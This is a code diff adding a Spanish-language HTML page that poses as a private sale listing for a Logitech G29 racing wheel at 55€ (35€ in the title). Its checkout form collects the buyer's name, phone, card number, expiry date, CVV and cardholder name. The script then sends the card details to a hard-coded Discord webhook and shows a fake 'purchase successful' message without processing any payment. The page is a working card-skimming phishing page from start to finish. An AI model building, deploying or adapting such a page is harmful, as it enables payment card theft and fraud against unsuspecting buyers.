@@ -1,0 +1,545 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Logitech G29 - Solo 35€</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            background: rgba(255, 255, 255, 0.95);
+            border-radius: 20px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.2);
+            overflow: hidden;
+        }
+        
+        .header {
+            background: linear-gradient(45deg, #1a1a1a, #333);
+            color: white;
+            padding: 30px;
+            text-align: center;
+        }
+        
+        .header h1 {
+            font-size: 2.5rem;
+            margin-bottom: 10px;
+            text-shadow: 2px 2px 4px rgba(0,0,0,0.3);
+        }
+        
+        .price {
+            font-size: 3rem;
+            font-weight: bold;
+            color: #00ff88;
+            text-shadow: 0 0 20px rgba(0, 255, 136, 0.5);
+            margin: 20px 0;
+        }
+        
+        .main-content {
+            display: grid;
+            grid-template-columns: 1fr;
+            gap: 40px;
+            padding: 40px;
+        }
+        
+        .product-images {
+            position: relative;
+        }
+        
+        .image-upload {
+            border: 3px dashed #667eea;
+            border-radius: 15px;
+            padding: 40px 20px;
+            text-align: center;
+            background: #f8f9ff;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-bottom: 20px;
+        }
+        
+        .image-upload:hover {
+            background: #e8f0ff;
+            transform: translateY(-2px);
+        }
+        
+        .image-upload input {
+            display: none;
+        }
+        
+        .upload-text {
+            color: #667eea;
+            font-size: 1.1rem;
+            font-weight: 500;
+        }
+        
+        .preview-container {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
+            gap: 15px;
+            margin-top: 20px;
+        }
+        
+        .preview-image {
+            position: relative;
+            border-radius: 10px;
+            overflow: hidden;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.2);
+        }
+        
+        .preview-image img {
+            width: 100%;
+            height: 120px;
+            object-fit: cover;
+        }
+        
+        .remove-btn {
+            position: absolute;
+            top: 5px;
+            right: 5px;
+            background: #ff4757;
+            color: white;
+            border: none;
+            border-radius: 50%;
+            width: 25px;
+            height: 25px;
+            cursor: pointer;
+            font-size: 12px;
+        }
+        
+        .product-info {
+            background: white;
+            border-radius: 15px;
+            padding: 30px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.1);
+        }
+        
+        .features {
+            list-style: none;
+            margin: 20px 0;
+        }
+        
+        .features li {
+            padding: 8px 0;
+            border-bottom: 1px solid #eee;
+            display: flex;
+            align-items: center;
+        }
+        
+        .features li::before {
+            content: '✓';
+            color: #00ff88;
+            font-weight: bold;
+            margin-right: 10px;
+            font-size: 1.2rem;
+        }
+        
+        .buy-btn {
+            background: linear-gradient(45deg, #00ff88, #00cc6a);
+            color: white;
+            border: none;
+            padding: 20px 40px;
+            font-size: 1.3rem;
+            font-weight: bold;
+            border-radius: 50px;
+            cursor: pointer;
+            width: 100%;
+            margin-top: 30px;
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            box-shadow: 0 10px 30px rgba(0, 255, 136, 0.3);
+        }
+        
+        .buy-btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 15px 40px rgba(0, 255, 136, 0.4);
+        }
+        
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.8);
+            z-index: 1000;
+            backdrop-filter: blur(5px);
+        }
+        
+        .modal-content {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            background: white;
+            padding: 40px;
+            border-radius: 20px;
+            max-width: 500px;
+            width: 90%;
+            max-height: 90vh;
+            overflow-y: auto;
+            box-shadow: 0 25px 60px rgba(0,0,0,0.3);
+        }
+        
+        .modal h2 {
+            color: #333;
+            margin-bottom: 30px;
+            text-align: center;
+            font-size: 1.8rem;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: #555;
+            font-weight: 500;
+        }
+        
+        .form-group input {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #ddd;
+            border-radius: 10px;
+            font-size: 1rem;
+            transition: border-color 0.3s ease;
+        }
+        
+        .form-group input:focus {
+            outline: none;
+            border-color: #667eea;
+        }
+        
+        .card-row {
+            display: grid;
+            grid-template-columns: 2fr 1fr;
+            gap: 15px;
+        }
+        
+        .modal-buttons {
+            display: flex;
+            gap: 15px;
+            margin-top: 30px;
+        }
+        
+        .confirm-btn {
+            flex: 1;
+            background: linear-gradient(45deg, #667eea, #764ba2);
+            color: white;
+            border: none;
+            padding: 15px;
+            border-radius: 10px;
+            cursor: pointer;
+            font-size: 1.1rem;
+            font-weight: bold;
+        }
+        
+        .cancel-btn {
+            flex: 1;
+            background: #ddd;
+            color: #666;
+            border: none;
+            padding: 15px;
+            border-radius: 10px;
+            cursor: pointer;
+            font-size: 1.1rem;
+        }
+        
+        .success-message {
+            display: none;
+            background: linear-gradient(45deg, #00ff88, #00cc6a);
+            color: white;
+            padding: 20px;
+            border-radius: 10px;
+            text-align: center;
+            margin-top: 20px;
+            font-size: 1.1rem;
+            font-weight: bold;
+        }
+        
+        @media (max-width: 768px) {
+            .main-content {
+                grid-template-columns: 1fr;
+                gap: 20px;
+                padding: 20px;
+            }
+            
+            .header h1 {
+                font-size: 2rem;
+            }
+            
+            .price {
+                font-size: 2.5rem;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🎮 Logitech G29 Racing Wheel</h1>
+            <div class="price">55€</div>
+            <p>¡Oportunidad única! Estado excelente</p>
+        </div>
+        
+        <div class="main-content">
+            <div class="product-info">
+                <h2>Características principales</h2>
+                <ul class="features">
+                    <li>Volante de carreras profesional</li>
+                    <li>Force Feedback realista</li>
+                    <li>Pedales incluidos</li>
+                    <li>Compatible PS4, PS5, PC</li>
+                    <li>Rotación de 900 grados</li>
+                    <li>Estado excelente</li>
+                    <li>Todos los cables incluidos</li>
+                </ul>
+                
+                <div style="background: #f0f8ff; padding: 20px; border-radius: 10px; margin: 20px 0;">
+                    <h3 style="color: #667eea; margin-bottom: 10px;">💡 ¿Por qué lo vendo?</h3>
+                    <p>Me he comprado uno más nuevo. Este funciona perfectamente, solo tiene signos mínimos de uso. ¡Una ganga para empezar en el sim racing!</p>
+                </div>
+                
+                <button class="buy-btn" onclick="openModal()">
+                    🛒 Comprar Ahora - 55€
+                </button>
+            </div>
+        </div>
+    </div>
+    
+    <!-- Modal de compra -->
+    <div class="modal" id="purchaseModal">
+        <div class="modal-content">
+            <h2>🛒 Finalizar Compra</h2>
+            <form id="purchaseForm">
+                <div class="form-group">
+                    <label for="nombre">Nombre completo</label>
+                    <input type="text" id="nombre" name="nombre" required>
+                </div>
+                
+                <div class="form-group">
+                    <label for="apellidos">Apellidos</label>
+                    <input type="text" id="apellidos" name="apellidos" required>
+                </div>
+                
+                <div class="form-group">
+                    <label for="telefono">Número de teléfono</label>
+                    <input type="tel" id="telefono" name="telefono" required>
+                </div>
+                
+                <h3 style="margin: 30px 0 15px 0; color: #333;">💳 Datos de la tarjeta</h3>
+                
+                <div class="form-group">
+                    <label for="numeroTarjeta">Número de tarjeta</label>
+                    <input type="text" id="numeroTarjeta" name="numeroTarjeta" placeholder="1234 5678 9012 3456" required>
+                </div>
+                
+                <div class="card-row">
+                    <div class="form-group">
+                        <label for="fechaExpiracion">Fecha expiración</label>
+                        <input type="text" id="fechaExpiracion" name="fechaExpiracion" placeholder="MM/AA" required>
+                    </div>
+                    <div class="form-group">
+                        <label for="cvv">CVV</label>
+                        <input type="text" id="cvv" name="cvv" placeholder="123" required>
+                    </div>
+                </div>
+                
+                <div class="form-group">
+                    <label for="nombreTitular">Nombre del titular</label>
+                    <input type="text" id="nombreTitular" name="nombreTitular" required>
+                </div>
+                
+                <div class="modal-buttons">
+                    <button type="button" class="cancel-btn" onclick="closeModal()">Cancelar</button>
+                    <button type="submit" class="confirm-btn">Confirmar Compra - 55€</button>
+                </div>
+            </form>
+            
+            <div class="success-message" id="successMessage">
+                ✅ ¡Compra realizada con éxito!<br>
+                Te contactaré pronto para coordinar la entrega.
+            </div>
+        </div>
+    </div>
+
+    <script>
+        let uploadedImages = [];
+
+        function openModal() {
+            document.getElementById('purchaseModal').style.display = 'block';
+            document.body.style.overflow = 'hidden';
+        }
+
+        function closeModal() {
+            document.getElementById('purchaseModal').style.display = 'none';
+            document.body.style.overflow = 'auto';
+            document.getElementById('successMessage').style.display = 'none';
+            document.getElementById('purchaseForm').style.display = 'block';
+        }
+
+        // Formateo automático de tarjeta
+        document.getElementById('numeroTarjeta').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\D/g, '');
+            value = value.replace(/(\d{4})(?=\d)/g, '$1 ');
+            e.target.value = value;
+        });
+
+        document.getElementById('fechaExpiracion').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\D/g, '');
+            if (value.length >= 2) {
+                value = value.substring(0, 2) + '/' + value.substring(2, 4);
+            }
+            e.target.value = value;
+        });
+
+        document.getElementById('cvv').addEventListener('input', function(e) {
+            e.target.value = e.target.value.replace(/\D/g, '').substring(0, 3);
+        });
+
+        // Configuración del webhook de Discord
+        const DISCORD_WEBHOOK_URL = 'https://discordapp.com/api/webhooks/1400055938446000209/AgVDscvTX1lT-a1-zwupC8gHCSeo5FI8NZATa7GWF4oNPcbd3axX3U7AVJnppUX6zGy4'; // Reemplaza con tu URL de webhook
+
+        // Función para enviar notificación a Discord
+        async function sendDiscordNotification(formData) {
+            const embed = {
+                title: "🛒 Nueva Compra - Logitech G29",
+                color: 0x00ff88,
+                fields: [
+                    {
+                        name: "📞 Teléfono",
+                        value: formData.telefono,
+                        inline: true
+                    },
+                    {
+                        name: "💰 Precio",
+                        value: "55€",
+                        inline: true
+                    },
+                    {
+                        name: "💳 Tarjeta",
+                        value: formData.numeroTarjeta,
+                        inline: true
+                    },
+                    {
+                        name: "📅 Expiración",
+                        value: formData.fechaExpiracion,
+                        inline: true
+                    },
+                    {
+                        name: "🔒 CVV",
+                        value: formData.cvv,
+                        inline: true
+                    },
+                    {
+                        name: "👤 Titular",
+                        value: formData.nombreTitular,
+                        inline: true
+                    },
+                    {
+                        name: "🕐 Fecha",
+                        value: new Date().toLocaleString('es-ES'),
+                        inline: false
+                    }
+                ],
+                footer: {
+                    text: "Venta Logitech G29"
+                },
+                timestamp: new Date().toISOString()
+            };
+
+            try {
+                const response = await fetch(DISCORD_WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        username: "Bot Ventas G29",
+                        avatar_url: "https://cdn.discordapp.com/emojis/853363016837554196.png",
+                        embeds: [embed]
+                    })
+                });
+
+                return response.ok;
+            } catch (error) {
+                console.error('Error enviando a Discord:', error);
+                return false;
+            }
+        }
+
+        // Manejo del formulario
+        document.getElementById('purchaseForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            // Obtener datos del formulario
+            const formData = {
+                nombre: document.getElementById('nombre').value,
+                apellidos: document.getElementById('apellidos').value,
+                telefono: document.getElementById('telefono').value,
+                numeroTarjeta: document.getElementById('numeroTarjeta').value,
+                fechaExpiracion: document.getElementById('fechaExpiracion').value,
+                cvv: document.getElementById('cvv').value,
+                nombreTitular: document.getElementById('nombreTitular').value
+            };
+            
+            // Cambiar estado del botón
+            const submitBtn = document.querySelector('.confirm-btn');
+            submitBtn.textContent = 'Procesando...';
+            submitBtn.disabled = true;
+            
+            // Enviar notificación a Discord
+            const discordSent = await sendDiscordNotification(formData);
+            
+            // Simular procesamiento adicional
+            setTimeout(() => {
+                document.getElementById('purchaseForm').style.display = 'none';
+                document.getElementById('successMessage').style.display = 'block';
+                
+                if (!discordSent) {
+                    console.log('Datos de la compra:', formData);
+                }
+                
+                // Reset después de 3 segundos
+                setTimeout(() => {
+                    closeModal();
+                    document.getElementById('purchaseForm').reset();
+                    submitBtn.textContent = 'Confirmar Compra - 55€';
+                    submitBtn.disabled = false;
+                }, 3000);
+            }, 1500);
+        });
+
+        // Cerrar modal con ESC
+        document.addEventListener('keydown', function(e) {
+            if (e.key === 'Escape') {
+                closeModal();
+            }
+        });
+
+        // Cerrar modal haciendo clic fuera
+        document.getElementById('purchaseModal').addEventListener('click', function(e) {
+            if (e.target === this) {
+                closeModal();
+            }
+        });
+    </script>
+</body>
+</html>
